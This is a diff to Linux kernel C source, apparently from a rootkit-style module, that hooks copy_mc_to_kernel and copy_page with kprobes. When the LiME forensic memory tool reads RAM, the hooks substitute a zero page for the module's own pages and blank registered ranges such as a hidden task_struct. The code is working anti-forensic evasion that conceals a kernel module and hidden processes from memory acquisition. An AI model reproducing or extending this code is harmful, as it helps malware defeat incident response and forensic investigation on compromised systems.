@@ -734,7 +734,6 @@ notrace void sd_unregister_mod_pages(const void *va, size_t size)
 static char sd_zero_page[PAGE_SIZE] __attribute__((aligned(PAGE_SIZE)));
 
 static char sd_scratch_page[PAGE_SIZE] __attribute__((aligned(PAGE_SIZE)));
-static DEFINE_SPINLOCK(sd_scratch_lock);
 
 #define SD_MAX_PARTIAL 768
 struct sd_partial_entry {
@@ -842,37 +841,35 @@ next:
     }
 }
 
-static struct kprobe sd_copy_mc_kp;
-static int sd_copy_mc_kp_active = 0;
-
-static int notrace sd_copy_mc_pre(struct kprobe *p, struct pt_regs *regs)
+/* Shared LiME-read redaction for copy_mc_to_kernel (>=5.8) and copy_page
+ * (<5.8): redirect a full module page to sd_zero_page; for a page carrying a
+ * registered partial range (hidden task_struct), build a redacted copy with
+ * the registered ranges zeroed. Returns NULL when the page is not ours.
+ * sd_pages_lock serializes the partial-table walk against pruning and the
+ * scratch build; the caller still needs its own lifetime for the returned
+ * scratch pointer (see sd_scratch_page users). */
+static notrace const void *sd_redact_read_page(const void *src)
 {
-    void *src = (void *)regs->si;
     unsigned long off = (unsigned long)src & ~PAGE_MASK;
     unsigned long n = PAGE_SIZE - off;
     unsigned long phys = 0;
+    unsigned long flags;
     int i, found_partial = 0;
+    const void *out = NULL;
 
     if (!sd_mod_phys_count && !sd_partial_count)
-        return 0;
-
-    if (virt_addr_valid(src)) {
-        phys = virt_to_phys(src) & PAGE_MASK;
-    } else {
-        struct page *pg = vmalloc_to_page(src);
-        if (pg)
-            phys = page_to_phys(pg) & PAGE_MASK;
-    }
-
+        return NULL;
+    if (!src)
+        return NULL;
+    phys = sd_va_phys(src);
     if (!phys)
-        return 0;
+        return NULL;
+    if (sd_is_mod_page(phys))
+        return sd_zero_page + off;
+    if (!sd_partial_count)
+        return NULL;
 
-    if (sd_is_mod_page(phys)) {
-        regs->si = (unsigned long)(sd_zero_page + off);
-        return 0;
-    }
-
-    spin_lock(&sd_scratch_lock);
+    spin_lock_irqsave(&sd_pages_lock, flags);
     for (i = 0; i < sd_partial_count; i++) {
         if (sd_partial[i].phys != phys)
             continue;
@@ -884,9 +881,20 @@ static int notrace sd_copy_mc_pre(struct kprobe *p, struct pt_regs *regs)
         memset(sd_scratch_page + sd_partial[i].off, 0, sd_partial[i].len);
     }
     if (found_partial)
-        regs->si = (unsigned long)(sd_scratch_page + off);
-    spin_unlock(&sd_scratch_lock);
+        out = sd_scratch_page + off;
+    spin_unlock_irqrestore(&sd_pages_lock, flags);
+    return out;
+}
 
+static struct kprobe sd_copy_mc_kp;
+static int sd_copy_mc_kp_active = 0;
+
+static int notrace sd_copy_mc_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    const void *out = sd_redact_read_page((const void *)regs->si);
+
+    if (out)
+        regs->si = (unsigned long)out;
     return 0;
 }
 
@@ -921,22 +929,16 @@ static void sd_copy_mc_kprobe_remove(void)
 static struct kprobe sd_copy_page_kp;
 static int sd_copy_page_kp_active = 0;
 
+/* LiME before 5.8 reads each RAM page with copy_page(vpage, page_address(p))
+ * (LiME src/main.c #else branch). copy_page(to, from): regs->si = from.
+ * Same redaction contract as copy_mc_to_kernel: full module page ->
+ * sd_zero_page, registered partial range -> redacted scratch copy. */
 static int notrace sd_copy_page_pre(struct kprobe *p, struct pt_regs *regs)
 {
-    void *src = (void *)regs->si;
-    unsigned long phys = 0;
+    const void *out = sd_redact_read_page((const void *)regs->si);
 
-    if (!sd_mod_phys_count)
-        return 0;
-    if (virt_addr_valid(src))
-        phys = virt_to_phys(src) & PAGE_MASK;
-    else {
-        struct page *pg = vmalloc_to_page(src);
-        if (pg)
-            phys = page_to_phys(pg) & PAGE_MASK;
-    }
-    if (phys && sd_is_mod_page(phys))
-        regs->si = (unsigned long)sd_zero_page;
+    if (out)
+        regs->si = (unsigned long)out;
     return 0;
 }
 
@@ -981,7 +983,6 @@ static void sd_copy_page_kprobe_remove(void)
  * both classes must be redacted here. Returns NULL when the buffer is not
  * module-owned or spans more than the page. */
 static char sd_wscratch_page[PAGE_SIZE] __attribute__((aligned(PAGE_SIZE)));
-static DEFINE_SPINLOCK(sd_wscratch_lock);
 
 static notrace const void *sd_redact_src(const void *buf, size_t count)
 {
@@ -1008,7 +1009,7 @@ static notrace const void *sd_redact_src(const void *buf, size_t count)
         return sd_zero_page + off;
     if (!sd_partial_count)
         return NULL;
-    spin_lock_irqsave(&sd_wscratch_lock, flags);
+    spin_lock_irqsave(&sd_pages_lock, flags);
     for (i = 0; i < sd_partial_count; i++) {
         if (sd_partial[i].phys != phys)
             continue;
@@ -1019,7 +1020,7 @@ static notrace const void *sd_redact_src(const void *buf, size_t count)
         }
         memset(sd_wscratch_page + sd_partial[i].off, 0, sd_partial[i].len);
     }
-    spin_unlock_irqrestore(&sd_wscratch_lock, flags);
+    spin_unlock_irqrestore(&sd_pages_lock, flags);
     return found_partial ? (const void *)(sd_wscratch_page + off) : NULL;
 }
 
